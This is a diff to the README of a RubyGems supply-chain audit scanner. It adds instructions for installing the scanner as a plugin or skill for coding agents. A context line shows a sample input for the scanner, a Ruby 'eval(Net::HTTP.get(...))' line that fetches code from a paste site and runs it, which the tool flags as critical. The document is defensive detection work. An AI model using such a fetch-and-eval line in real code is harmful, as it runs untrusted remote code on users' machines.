@@ -12,6 +12,17 @@ python rubygems_audit.py --text 'eval(Net::HTTP.get(URI("https://pastebin.com/ra
 #     CRITICAL Remote Code Eval  <text>:1  (install)
 ```
 
+## Use it from your coding agent
+
+```
+/plugin install rubygems-audit --marketplace eltociear/supply-chain-audit     # Claude Code
+npx skills add eltociear/rubygems-audit                                       # Codex, Cursor and others
+```
+
+Then ask, for example, *"Are these Ruby gems safe to install?"* The agent runs the scanner, reads the flagged code and explains
+what it found. For all 24 ecosystems at once, install
+[supply-chain-audit](https://github.com/eltociear/supply-chain-audit) instead.
+
 ## Why this exists
 
 RubyGems runs third-party Ruby on your machine at several points, and only the last one is
